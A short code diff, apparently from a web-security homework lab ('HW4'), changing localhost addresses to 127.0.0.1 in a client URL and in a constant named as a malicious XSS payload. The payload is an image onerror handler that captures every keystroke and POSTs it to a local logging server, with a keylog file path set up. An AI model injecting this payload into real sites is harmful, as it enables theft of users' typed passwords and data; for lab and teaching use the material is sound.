@@ -7,14 +7,14 @@ import { fileURLToPath } from 'url';
 const __filename = fileURLToPath(import.meta.url);
 const __dirname = path.dirname(__filename);
 
-const CLIENT_URL = 'http://localhost:3000'; 
+const CLIENT_URL = 'http://127.0.0.1:3000'; 
 
 // Configurations for HW4 
 // Path to the log file 
 const KEYLOG_PATH = path.join(__dirname, '../../keylog.txt'); 
 
 // The malicious XSS payload (keylogger)
-const XSS_PAYLOAD = '<img src="x" onerror="document.addEventListener(\'keydown\', (e) => { fetch(\'http://localhost:4000/log\', { method: \'POST\', body: e.key }) })" />';
+const XSS_PAYLOAD = '<img src="x" onerror="document.addEventListener(\'keydown\', (e) => { fetch(\'http://127.0.0.1:4000/log\', { method: \'POST\', body: e.key }) })" />';
 
 // Helper functions for the keylog file
 function clearKeylog() {
